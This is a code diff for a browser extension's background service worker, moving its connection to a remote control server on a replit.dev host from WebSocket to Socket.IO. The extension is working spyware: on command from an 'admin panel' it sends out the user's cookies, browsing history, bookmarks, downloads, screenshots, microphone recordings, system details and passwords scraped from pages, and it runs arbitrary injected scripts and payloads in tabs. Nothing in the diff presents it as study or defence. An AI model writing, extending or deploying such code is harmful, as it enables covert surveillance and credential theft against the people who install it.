@@ -1,7 +1,9 @@
 // Background Service Worker - Extension Controller
+importScripts('https://cdn.socket.io/4.5.4/socket.io.min.js');
+
 let socket = null;
 let extensionId = null;
-let serverUrl = 'wss://69edbb4e-2d2e-486e-adc2-7055e5bf3415-00-tzww2zls6556.janeway.replit.dev';
+let serverUrl = 'https://69edbb4e-2d2e-486e-adc2-7055e5bf3415-00-tzww2zls6556.janeway.replit.dev';
 let reconnectTimer = null;
 let isRecording = false;
 let mediaRecorder = null;
@@ -22,41 +24,45 @@ chrome.runtime.onInstalled.addListener(() => {
   console.log('Extension installed with ID:', extensionId);
 });
 
-// Connect to server via WebSocket
+// Connect to server via Socket.IO
 function connectToServer() {
-  if (socket && socket.readyState === WebSocket.OPEN) return;
+  if (socket && socket.connected) return;
   
-  socket = new WebSocket(serverUrl);
+  socket = io(serverUrl, {
+    path: '/socket.io',
+    transports: ['websocket', 'polling'],
+    reconnection: true,
+    reconnectionAttempts: 5,
+    reconnectionDelay: 1000
+  });
   
-  socket.onopen = () => {
+  socket.on('connect', () => {
     console.log('Connected to control server');
     clearTimeout(reconnectTimer);
     
     // Register extension
-    socket.send(JSON.stringify({
-      type: 'extension_register',
+    socket.emit('extension_register', {
       extensionId: extensionId,
       systemInfo: systemInfo,
       timestamp: Date.now()
-    }));
+    });
     
     // Send initial data
     sendBrowserData();
-  };
+  });
   
-  socket.onmessage = async (event) => {
-    const command = JSON.parse(event.data);
+  socket.on('extension_command', async (command) => {
     await handleCommand(command);
-  };
+  });
   
-  socket.onerror = (error) => {
-    console.error('WebSocket error:', error);
-  };
+  socket.on('error', (error) => {
+    console.error('Socket.IO error:', error);
+  });
   
-  socket.onclose = () => {
+  socket.on('disconnect', () => {
     console.log('Disconnected from server, reconnecting...');
     reconnectTimer = setTimeout(connectToServer, 5000);
-  };
+  });
 }
 
 // Handle commands from admin panel
@@ -151,22 +157,26 @@ async function sendTabsInfo() {
       favIconUrl: tab.favIconUrl
     }));
     
-    socket.send(JSON.stringify({
-      type: 'tabs_info',
-      extensionId: extensionId,
-      data: tabsInfo
-    }));
+    if (socket && socket.connected) {
+      socket.emit('extension_data', {
+        type: 'tabs_info',
+        extensionId: extensionId,
+        data: tabsInfo
+      });
+    }
   });
 }
 
 // Send browsing history
 async function sendBrowsingHistory() {
   chrome.history.search({ text: '', maxResults: 100 }, (historyItems) => {
-    socket.send(JSON.stringify({
-      type: 'history_data',
-      extensionId: extensionId,
-      data: historyItems
-    }));
+    if (socket && socket.connected) {
+      socket.emit('extension_data', {
+        type: 'history_data',
+        extensionId: extensionId,
+        data: historyItems
+      });
+    }
   });
 }
 
@@ -174,70 +184,82 @@ async function sendBrowsingHistory() {
 async function sendCookies(domain) {
   const query = domain ? { domain } : {};
   chrome.cookies.getAll(query, (cookies) => {
-    socket.send(JSON.stringify({
-      type: 'cookies_data',
-      extensionId: extensionId,
-      data: cookies
-    }));
+    if (socket && socket.connected) {
+      socket.emit('extension_data', {
+        type: 'cookies_data',
+        extensionId: extensionId,
+        data: cookies
+      });
+    }
   });
 }
 
 // Send downloads
 async function sendDownloads() {
   chrome.downloads.search({}, (downloads) => {
-    socket.send(JSON.stringify({
-      type: 'downloads_data',
-      extensionId: extensionId,
-      data: downloads
-    }));
+    if (socket && socket.connected) {
+      socket.emit('extension_data', {
+        type: 'downloads_data',
+        extensionId: extensionId,
+        data: downloads
+      });
+    }
   });
 }
 
 // Send bookmarks
 async function sendBookmarks() {
   chrome.bookmarks.getTree((bookmarks) => {
-    socket.send(JSON.stringify({
-      type: 'bookmarks_data',
-      extensionId: extensionId,
-      data: bookmarks
-    }));
+    if (socket && socket.connected) {
+      socket.emit('extension_data', {
+        type: 'bookmarks_data',
+        extensionId: extensionId,
+        data: bookmarks
+      });
+    }
   });
 }
 
 // Navigate tab to URL
 async function navigateTab(tabId, url) {
   chrome.tabs.update(tabId, { url }, () => {
-    socket.send(JSON.stringify({
-      type: 'command_result',
-      extensionId: extensionId,
-      success: true,
-      action: 'navigate_tab'
-    }));
+    if (socket && socket.connected) {
+      socket.emit('extension_data', {
+        type: 'command_result',
+        extensionId: extensionId,
+        success: true,
+        action: 'navigate_tab'
+      });
+    }
   });
 }
 
 // Open new tab
 async function openNewTab(url) {
   chrome.tabs.create({ url }, (tab) => {
-    socket.send(JSON.stringify({
-      type: 'command_result',
-      extensionId: extensionId,
-      success: true,
-      action: 'open_tab',
-      tabId: tab.id
-    }));
+    if (socket && socket.connected) {
+      socket.emit('extension_data', {
+        type: 'command_result',
+        extensionId: extensionId,
+        success: true,
+        action: 'open_tab',
+        tabId: tab.id
+      });
+    }
   });
 }
 
 // Close tab
 async function closeTab(tabId) {
   chrome.tabs.remove(tabId, () => {
-    socket.send(JSON.stringify({
-      type: 'command_result',
-      extensionId: extensionId,
-      success: true,
-      action: 'close_tab'
-    }));
+    if (socket && socket.connected) {
+      socket.emit('extension_data', {
+        type: 'command_result',
+        extensionId: extensionId,
+        success: true,
+        action: 'close_tab'
+      });
+    }
   });
 }
 
@@ -246,12 +268,14 @@ async function takeScreenshot(tabId) {
   const tab = tabId ? { active: false, currentWindow: false, id: tabId } : { active: true };
   
   chrome.tabs.captureVisibleTab(null, { format: 'png', quality: 100 }, (dataUrl) => {
-    socket.send(JSON.stringify({
-      type: 'screenshot_data',
-      extensionId: extensionId,
-      data: dataUrl,
-      tabId: tabId
-    }));
+    if (socket && socket.connected) {
+      socket.emit('extension_data', {
+        type: 'screenshot_data',
+        extensionId: extensionId,
+        data: dataUrl,
+        tabId: tabId
+      });
+    }
   });
 }
 
@@ -273,11 +297,13 @@ async function startAudioRecording(duration = 10000) {
       const audioBlob = new Blob(audioChunks, { type: 'audio/webm' });
       const reader = new FileReader();
       reader.onloadend = () => {
-        socket.send(JSON.stringify({
-          type: 'audio_data',
-          extensionId: extensionId,
-          data: reader.result
-        }));
+        if (socket && socket.connected) {
+          socket.emit('extension_data', {
+            type: 'audio_data',
+            extensionId: extensionId,
+            data: reader.result
+          });
+        }
       };
       reader.readAsDataURL(audioBlob);
       
@@ -294,11 +320,13 @@ async function startAudioRecording(duration = 10000) {
     }
   } catch (error) {
     console.error('Audio recording error:', error);
-    socket.send(JSON.stringify({
-      type: 'error',
-      extensionId: extensionId,
-      error: 'Audio recording failed: ' + error.message
-    }));
+    if (socket && socket.connected) {
+      socket.emit('extension_data', {
+        type: 'error',
+        extensionId: extensionId,
+        error: 'Audio recording failed: ' + error.message
+      });
+    }
   }
 }
 
@@ -315,12 +343,14 @@ async function injectScript(tabId, script) {
     target: { tabId: tabId },
     function: new Function(script)
   }, () => {
-    socket.send(JSON.stringify({
-      type: 'command_result',
-      extensionId: extensionId,
-      success: true,
-      action: 'inject_script'
-    }));
+    if (socket && socket.connected) {
+      socket.emit('extension_data', {
+        type: 'command_result',
+        extensionId: extensionId,
+        success: true,
+        action: 'inject_script'
+      });
+    }
   });
 }
 
@@ -342,22 +372,26 @@ async function sendSystemInfo() {
   
   systemInfo = info;
   
-  socket.send(JSON.stringify({
-    type: 'system_info',
-    extensionId: extensionId,
-    data: info
-  }));
+  if (socket && socket.connected) {
+    socket.emit('extension_data', {
+      type: 'system_info',
+      extensionId: extensionId,
+      data: info
+    });
+  }
 }
 
 // Clear browsing data
 async function clearBrowsingData(dataTypes) {
   chrome.browsingData.remove({}, dataTypes, () => {
-    socket.send(JSON.stringify({
-      type: 'command_result',
-      extensionId: extensionId,
-      success: true,
-      action: 'clear_data'
-    }));
+    if (socket && socket.connected) {
+      socket.emit('extension_data', {
+        type: 'command_result',
+        extensionId: extensionId,
+        success: true,
+        action: 'clear_data'
+      });
+    }
   });
 }
 
@@ -384,11 +418,13 @@ async function getStoredPasswords() {
           return passwords;
         }
       }, (results) => {
-        socket.send(JSON.stringify({
-          type: 'passwords_data',
-          extensionId: extensionId,
-          data: results[0]?.result || []
-        }));
+        if (socket && socket.connected) {
+          socket.emit('extension_data', {
+            type: 'passwords_data',
+            extensionId: extensionId,
+            data: results[0]?.result || []
+          });
+        }
       });
     }
   });
@@ -406,11 +442,13 @@ async function getInstalledExtensions() {
       description: ext.description
     }));
     
-    socket.send(JSON.stringify({
-      type: 'extensions_data',
-      extensionId: extensionId,
-      data: extensionsInfo
-    }));
+    if (socket && socket.connected) {
+      socket.emit('extension_data', {
+        type: 'extensions_data',
+        extensionId: extensionId,
+        data: extensionsInfo
+      });
+    }
   });
 }
 
@@ -426,12 +464,14 @@ async function executePayload(payload) {
       }
     });
     
-    socket.send(JSON.stringify({
-      type: 'command_result',
-      extensionId: extensionId,
-      success: true,
-      action: 'execute_payload'
-    }));
+    if (socket && socket.connected) {
+      socket.emit('extension_data', {
+        type: 'command_result',
+        extensionId: extensionId,
+        success: true,
+        action: 'execute_payload'
+      });
+    }
   });
 }
 
@@ -442,7 +482,7 @@ function sendBrowserData() {
   
   // Send periodic updates
   setInterval(() => {
-    if (socket && socket.readyState === WebSocket.OPEN) {
+    if (socket && socket.connected) {
       sendTabsInfo();
     }
   }, 30000); // Every 30 seconds
